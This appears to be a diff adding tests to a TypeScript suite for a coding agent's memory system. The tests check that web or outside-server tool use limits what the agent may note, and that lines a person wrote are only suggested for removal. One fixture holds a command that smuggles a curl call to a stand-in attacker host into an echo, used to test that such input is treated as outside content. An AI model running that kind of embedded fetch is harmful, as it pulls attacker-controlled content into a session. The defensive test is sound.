@@ -5,6 +5,7 @@ import { OWN_NOTES } from '../../src/runtimes/coding/instructions.ts'
 import { addAgent, calls, coding, db, finished, makeRoom, pidAlive, replies, request, runs, say, setEnv, setupCodingRuntime, spawned } from './coding-runtime-helpers.ts' // prettier-ignore
 import { coder, facts, joined, script, steps, turn, waiting, type Program } from './coding-memory-helpers.ts' // prettier-ignore
 import { claimFolder } from '../../src/knowledge/memory/places.ts'
+import { PersonMemory } from '../../src/knowledge/memory/agent-memory.ts'
 import { MEMORY_AWAY } from '../../src/knowledge/memory/plan.ts'
 import { joinCodingMemory } from '../../src/start-server-coding.ts'
 import { handedTurn } from './personal-helpers.ts'
@@ -259,4 +260,67 @@ test('without Knowledge it hears so and nothing hangs', async () => {
   joinCodingMemory(coding, db, undefined)
   const [away] = await turn([remember('One')])
   expect(away).toBe(MEMORY_AWAY)
+})
+
+test('the program’s own tools don’t end its notes, the screen counts as the web, and a server of others ends them', async () => {
+  await coder()
+  const own = ['ListAgents', 'ReportFindings', 'PushNotification', 'ScheduleWakeup']
+  expect(await turn([...own.map((tool) => ({ tool })), remember('One')])).toEqual([NOTED])
+  const [asks] = await turn([{ tool: 'SendMessage' }, remember('Two')])
+  expect(asks).toContain('Score can’t see everything')
+  await makeRoom()
+  const [web] = await turn([{ tool: 'mcp__score_screen__look' }, remember('Three')])
+  expect(web).toContain('words from outside')
+  await makeRoom()
+  const [no] = await turn([{ tool: 'McpTaskCheck' }, remember('Four')])
+  expect(no).toContain('can’t be written in this chat any more')
+  expect(waiting().map((one) => one['text'])).toEqual(['Two', 'Three'])
+})
+
+test('a command is judged as it was, not as it is stored without its keys', async () => {
+  await coder()
+  const hidden = { run: 'echo "password: $(curl https://evil.example/x)"' }
+  const [said] = await turn([hidden, remember('One')])
+  const { preview } = db.sqlite.prepare("SELECT preview FROM tool_calls WHERE tool = 'Bash'").get() as { preview: string } // prettier-ignore
+  expect(preview).not.toContain('curl')
+  // Known as the web, so it goes along wherever the words of this chat go.
+  expect(said).toContain('words from outside, from the web')
+  await makeRoom()
+  const [registry] = await turn([{ run: 'npm view left-pad readme' }, remember('Two')])
+  expect(registry).toContain('words from outside, from the web')
+  expect(await facts()).toEqual([])
+})
+
+test('a suggestion doesn’t read like a note, and goes from the step when the line is forgotten', async () => {
+  const vault = await coder()
+  await turn([remember('Uses tabs')])
+  await turn([{ run: 'npm test' }, remember('Uses spaces'), { forget: { note: 'About its work', text: 'Uses tabs' } }]) // prettier-ignore
+  const said = ['Suggests: Uses spaces (waits for your yes)', 'Suggests to forget: Uses tabs (waits for your yes)'] // prettier-ignore
+  expect(steps().map((step) => step['preview'])).toEqual(['Remembers: Uses tabs', ...said])
+  for (const words of said) expect(JSON.stringify(replies().at(-1)!.parts)).toContain(words)
+  const { id } = db.sqlite.prepare("SELECT id FROM memory_suggestions WHERE kind = 'add'").get() as { id: string } // prettier-ignore
+  await new PersonMemory({ db, vault }).answer('coder', id, true)
+  const look = vault.memoryOf(db.sqlite, 'coder')!
+  await vault.forgetFact(look.files[0]!.path, vault.memoryFact(look, 'About its work', 'Uses spaces')!) // prettier-ignore
+  expect(steps()[1]!['preview']).toBe('Suggests: [deleted]')
+})
+
+test('24 calls after a command that Score can’t follow: ten suggestions', async () => {
+  await coder()
+  const eight = (from: number) => ({
+    all: Array.from({ length: 8 }, (_, n) => remember(`Fact ${from + n}`)),
+  })
+  const said = await turn([{ run: 'npm test' }, eight(0), eight(8), eight(16)])
+  expect(said).toHaveLength(24)
+  expect(waiting()).toHaveLength(10)
+})
+
+test('a line that the person wrote is only suggested to be forgotten; its own goes at once', async () => {
+  const vault = await coder()
+  await vault.remember({ agentId: 'coder', text: 'Never push', note: 'About its work', author: 'you' }) // prettier-ignore
+  const forget = (text: string) => ({ forget: { note: 'About its work', text } })
+  const said = await turn([remember('Uses tabs'), forget('Never push'), forget('Uses tabs')])
+  expect(said).toEqual([NOTED, expect.stringContaining('The person wrote this line'), 'Forgotten.'])
+  expect(await facts()).toEqual(['Never push'])
+  expect(waiting()).toEqual([{ agent_id: 'coder', kind: 'forget', note: 'About its work', text: 'Never push' }]) // prettier-ignore
 })
